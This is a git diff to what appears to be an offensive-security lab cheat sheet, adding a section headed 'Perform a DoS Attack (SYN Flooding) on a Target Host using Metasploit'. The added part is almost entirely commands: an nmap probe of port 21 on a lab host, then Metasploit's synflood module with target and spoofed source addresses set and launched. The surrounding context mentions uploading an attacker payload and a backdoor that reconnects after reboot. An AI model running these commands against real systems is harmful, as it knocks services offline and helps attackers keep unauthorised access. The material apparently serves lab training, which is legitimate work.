@@ -386,6 +386,28 @@ upload /home/attacker/payload.exe
 # Switch to Windows 11 and reboot. This backdoor will be reconnected every time when Windows 11 was rebooted.
 ```
 
+### Perform a DoS Attack (SYN Flooding) on a Target Host using Metasploit
+
+```bash
+# check victim
+nmap -p 21 10.10.1.11
+
+# attack
+msfconsole
+use auxiliary/dos/tcp/synflood
+show options
+
+set RPORT 21
+
+# Target IP Address
+set RHOST 10.10.1.11
+
+# Spoofable IP Address
+set SHOST 10.10.1.19
+
+exploit
+```
+
 ## Windows Server 2019
 
 ### Privilege Escalation and Maintain Persistence using WMI
